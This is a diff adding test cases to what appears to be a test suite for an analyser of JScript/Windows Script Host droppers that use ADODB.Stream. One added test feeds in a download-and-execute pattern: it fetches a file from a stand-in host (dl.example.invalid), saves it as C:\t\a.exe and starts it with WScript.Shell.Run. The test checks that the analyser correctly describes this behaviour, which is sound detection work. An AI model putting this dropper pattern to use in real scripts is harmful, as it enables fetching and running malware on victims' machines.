@@ -799,6 +799,11 @@ test('ADODB.Stream: a write at a place overwrites, a read reads from the place a
   assert.deepEqual(layer("s.WriteText('var marker = 1;'); eval(s.ReadText());"), ['']);
   assert.deepEqual(layer("s.WriteText('WScript.Echo(1);WScript.Echo(2);'); s.Position = 0; eval(s.ReadText(15));"), ['WScript.Echo(1)']);
   assert.deepEqual(layer("s.WriteText('WScript.Echo(1);WScript.Echo(2);'); s.Position = 16; s.SetEOS(); s.Position = 0; eval(s.ReadText());"), ['WScript.Echo(1);']);
+  // Ended at a place not known: what it holds is not known; an answer
+  // cut there is a part of it, decoded by the script.
+  assert.deepEqual(layer("s.WriteText('WScript.Echo(1);'); s.Position = WScript.Arguments.length; s.SetEOS(); s.Position = 0; eval(s.ReadText());"), []);
+  assert.deepEqual(run(XHR + "var b = new ActiveXObject('ADODB.Stream'); b.Open(); b.Type = 1; b.Write(x.responseBody); b.Position = b.Size - 2; b.SetEOS(); b.SaveToFile('C:\\\\t\\\\a.exe', 2); new ActiveXObject('WScript.Shell').Run('C:\\\\t\\\\a.exe');").said,
+    ['the answer to GET http://dl.example.invalid/next is decoded by this script and saved to C:\\t\\a.exe; the script then starts C:\\t\\a.exe (WScript.Shell.Run)']);
   assert.deepEqual(layer("s.WriteText('WScript.Echo(1);'); s.Close(); s.Open(); s.Type = 2; s.Charset = 'us-ascii'; s.WriteText('WScript.Echo(2);'); s.Position = 0; eval(s.ReadText());"), ['WScript.Echo(2);']);
 });
 
